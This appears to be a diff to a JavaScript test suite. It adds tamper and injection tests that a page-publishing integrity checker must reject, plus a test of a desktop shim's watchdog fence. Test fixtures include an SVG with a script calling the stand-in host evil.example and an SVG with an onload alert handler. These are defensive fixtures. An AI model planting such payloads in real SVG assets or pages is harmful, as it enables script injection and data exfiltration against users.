@@ -3201,6 +3201,35 @@ async function testWave3ModularAppsUxAndPages() {
     assert.notEqual(runCheck().status, 0, 'publish_pages --check-dir MUST reject CSP appearing after <script>');
     fs.writeFileSync(idxPath, idxOrig);
     restoreManifests();
+
+    // Negative 11 (Audit M1): 1-byte tamper in bundled alien-os-icon-dark.svg -> MUST fail!
+    const svgPath = path.join(tmpPages, 'alien-os-icon-dark.svg');
+    const svgOrig = fs.readFileSync(svgPath);
+    fs.writeFileSync(svgPath, Buffer.concat([svgOrig, Buffer.from('\n')]));
+    assert.notEqual(runCheck().status, 0, 'Audit M1: publish_pages --check-dir MUST reject tampered alien-os-icon-dark.svg');
+    fs.writeFileSync(svgPath, svgOrig);
+
+    // Negative 12 (Audit M1): Re-pinned malicious SVG with <script> + https:// URL -> MUST fail!
+    const svgScript = Buffer.from(
+      '<svg xmlns="http://www.w3.org/2000/svg"><script>fetch("https://evil.example/x")</script></svg>',
+      'utf8',
+    );
+    fs.writeFileSync(svgPath, svgScript);
+    rePinFile('alien-os-icon-dark.svg', svgScript);
+    assert.notEqual(runCheck().status, 0, 'Audit M1: publish_pages --check-dir MUST reject re-pinned <script>/https:// in SVG');
+    fs.writeFileSync(svgPath, svgOrig);
+    restoreManifests();
+
+    // Negative 13 (Audit M1): Re-pinned SVG with inline onload event handler -> MUST fail!
+    const svgOnload = Buffer.from(
+      '<svg xmlns="http://www.w3.org/2000/svg" onload="alert(1)"><circle cx="8" cy="8" r="4"/></svg>',
+      'utf8',
+    );
+    fs.writeFileSync(svgPath, svgOnload);
+    rePinFile('alien-os-icon-dark.svg', svgOnload);
+    assert.notEqual(runCheck().status, 0, 'Audit M1: publish_pages --check-dir MUST reject inline onload handler in SVG');
+    fs.writeFileSync(svgPath, svgOrig);
+    restoreManifests();
   } finally {
     fs.rmSync(tmpPages, { recursive: true, force: true });
   }
@@ -3493,6 +3522,28 @@ async function testWave4AttackLabAndLazyBrowserV16() {
   );
   assert.equal(occWr.written, false);
   assert.equal(occWr.reason, 'PANEL_OCCLUDED');
+
+  // 12d (Audit M2): Kernel-initiated watchdog/kernel_lock fence hides docked drawers and measures fresh
+  // stage dims without desynchronizing curW/curH from the kernel framebuffer.
+  {
+    const kFence = await loadKernel();
+    let drawerOpen = true;
+    let hideCalls = 0;
+    const sFence = new DesktopHostShim(kFence, {
+      onHideDrawers: () => { hideCalls++; drawerOpen = false; },
+      measureStageDims: () => (drawerOpen ? { cw: 920, ch: 760 } : { cw: 1280, ch: 760 }),
+    });
+    sFence.bootDesktop(920, 760, 1000);
+    assert.equal(sFence.unlockWithFixture('alien-demo-unlock', 1100).lock_state, 1);
+    assert.equal(sFence.curW, 920);
+    sFence.bumpUiFence('watchdog');
+    assert.equal(drawerOpen, false, 'Audit M2: watchdog fence MUST hide open docked drawer');
+    assert.ok(hideCalls >= 1, 'Audit M2: onHideDrawers must run on watchdog fence');
+    assert.equal(sFence.curW, 1280, 'Audit M2: watchdog fence recompose MUST adopt expanded post-hide stage width');
+    const fbAfterFence = sFence.kernel.readFramebufferRgba(1280, 760);
+    assert.equal(fbAfterFence.length, 1280 * 760 * 4, 'Audit M2: kernel framebuffer must match 1280x760 after watchdog hide');
+    sFence.destroy();
+  }
 
   shim.destroy();
   console.log('[PASS] Group 12: Wave 4 Live Attack Lab (5/5 real-kernel denials + TCB strip parity) & Lazy AlienBrowser V16 Wasm32 Engine (0 cold fetch + SHA-256 tamper reject + 3 RGBA presets) OK');
